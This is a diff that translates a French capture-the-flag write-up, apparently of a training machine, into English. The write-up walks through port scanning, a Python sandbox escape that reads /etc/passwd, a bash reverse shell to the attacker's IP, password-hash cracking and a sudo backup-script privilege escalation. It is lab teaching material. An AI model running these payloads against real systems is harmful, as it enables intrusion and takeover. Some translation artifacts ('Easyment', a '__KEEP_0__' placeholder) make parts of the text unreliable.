@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (3002).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (3003).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.62 -oG allPorts
@@ -57,9 +57,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.62 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (3004).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,5000)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22.5000)
 
 ```bash
 nmap -sCV -p22,5000 10.10.11.62 -oN targeted
@@ -71,11 +71,11 @@ nmap -sCV -p22,5000 10.10.11.62 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (3006).png" alt=""><figcaption></figcaption></figure>
 
-Un éditeur de code Python est découvert sur le port 5000. Lors de tentatives d’injection classiques (`import os`, `exec`, etc.), des erreurs sont générées.
+A Python code editor is discovered on port 5000. During typical injection attempts (`import os`, `exec`, etc.), errors are generated.
 
 <figure><img src="../../../.gitbook/assets/image (3007).png" alt=""><figcaption></figcaption></figure>
 
-Pour contourner les restrictions, on utilise une boucle pour identifier une classe permettant l'accès aux fonctions intégrées (`__builtins__`) :
+To get around the restrictions, we use a loop to identify a class allowing access to the built-in functions (`__builtins__`):
 
 ```python
 for i in range(500):
@@ -87,13 +87,13 @@ for i in range(500):
         continue
 ```
 
-> Cette boucle Python tente d'exploiter une injection de template côté serveur (SSTI) en cherchant parmi les sous-classes des objets de base de Python (`object`) une qui donne accès à l’environnement global (`__globals__`) de sa méthode `__init__`. À chaque itération, elle tente de récupérer le dictionnaire des fonctions intégrées (`__builtins__`) en reconstruisant son nom pour éviter d’être détecté Easyment. Si l’objet obtenu contient la fonction `eval` (très dangereuse car elle permet d’exécuter du code arbitraire), alors l’indice de la classe est affiché. Ce code est souvent utilisé pour localiser une classe qui permet d’accéder à des fonctions critiques comme `eval`, `exec`, `open`, etc., dans le but d’en abuser.
+> This Python loop attempts to exploit server-side template injection (SSTI) by searching among the subclasses of Python's base objects (`object`) for one that provides access to the global environment (`__globals__`) of its `__init__` method. At each iteration, it attempts to retrieve the dictionary of built-in functions (`__builtins__`) by reconstructing its name to avoid being detected Easyment. If the object obtained contains the `eval` function (very dangerous because it allows arbitrary code to be executed), then the class index is displayed. This code is often used to locate a class that provides access to critical functions like `eval`, `exec`, `open`, etc., with the intention of abusing it.
 
 <figure><img src="../../../.gitbook/assets/image (3008).png" alt=""><figcaption></figcaption></figure>
 
 ### Lecture de `/etc/passwd`
 
-Une fois l’objet contenant `eval` identifié, nous exécutons :
+Once the object containing `eval` is identified, we execute:
 
 {% code overflow="wrap" %}
 ```python
@@ -101,13 +101,13 @@ print(''.__class__.__bases__[0].__subclasses__()[80].__init__.__globals__['__bui
 ```
 {% endcode %}
 
-Cela révèle deux utilisateurs : `martin` et `production`.
+This reveals two users: `martin` and `production`.
 
 <figure><img src="../../../.gitbook/assets/image (3009).png" alt=""><figcaption></figcaption></figure>
 
 ### **Reverse Shell**
 
-#### Mise en écoute sur le port 443 :
+#### Listening on port 443:
 
 ```bash
 nc -nvlp 443
@@ -115,7 +115,7 @@ nc -nvlp 443
 
 #### Script de reverse shell :
 
-Création d’un fichier `index.html` contenant :
+Creation of a `index.html` file containing:
 
 {% code overflow="wrap" %}
 ```bash
@@ -124,7 +124,7 @@ bash -i >& /dev/tcp/10.10.14.90/443 0>&1
 ```
 {% endcode %}
 
-Lancement d’un serveur web :
+Launching a web server:
 
 ```bash
 python3 -m http.server 80
@@ -159,11 +159,11 @@ stty rows 44 columns 184
 
 ## Privilege Escalation
 
-### Accès SSH avec l'utilisateur `martin`
+### SSH access with user `martin`
 
 <figure><img src="../../../.gitbook/assets/image (535).png" alt=""><figcaption></figcaption></figure>
 
-Nous découvrons un fichier `database.db`. Une inspection via SQLite nous révèle deux utilisateurs (`development`, `martin`) avec des hashs de mots de passe.
+We discover a `database.db` file. Inspection via SQLite reveals two users (`development`, `martin`) with password hashes.
 
 ```sql
 sqlite3 database.db
@@ -173,7 +173,7 @@ sqlite3 database.db
 
 <figure><img src="../../../.gitbook/assets/image (534).png" alt=""><figcaption></figcaption></figure>
 
-Crack des mots de passe avec [CrackStation](https://crackstation.net), puis connexion :
+Crack passwords with [CrackStation](__KEEP_0__), then connect:
 
 {% embed url="https://crackstation.net/" %}
 
@@ -189,7 +189,7 @@ ssh martin@10.10.11.62
 
 ### Sudo - backy.sh (script)
 
-Nous apprenons que `martin` peut exécuter `/usr/bin/backy.sh` en tant que root.
+We learn that `martin` can run `/usr/bin/backy.sh` as root.
 
 ```bash
 sudo -l
@@ -197,11 +197,11 @@ sudo -l
 
 <figure><img src="../../../.gitbook/assets/image (538).png" alt=""><figcaption></figcaption></figure>
 
-**Le script vérifie :**
+**The script checks:**
 
-* Que le fichier JSON donné existe,
-* Que chaque chemin dans `directories_to_archive` est sous `/var/` ou `/home/`,
-* Supprime les séquences `../` via `jq`.
+* Whether the given JSON file exists,
+* That each path in `directories_to_archive` is under `/var/` or `/home/`,
+* Removes `../` sequences via `jq`.
 
 ```bash
 #!/bin/bash
@@ -248,7 +248,7 @@ done
 
 **Contournement :**
 
-On configure un fichier `pwned.json` :
+We configure a `pwned.json` file:
 
 ```json
 {
@@ -259,7 +259,7 @@ On configure un fichier `pwned.json` :
 }
 ```
 
-Exécution :
+Execution:
 
 ```bash
 sudo /usr/bin/backy.sh pwned.json
@@ -267,7 +267,7 @@ sudo /usr/bin/backy.sh pwned.json
 
 <figure><img src="../../../.gitbook/assets/image (541).png" alt=""><figcaption></figcaption></figure>
 
-Décompression :
+Decompression:
 
 ```bash
 tar -xf code_home_.._.._._root_2025_April.tar.bz2
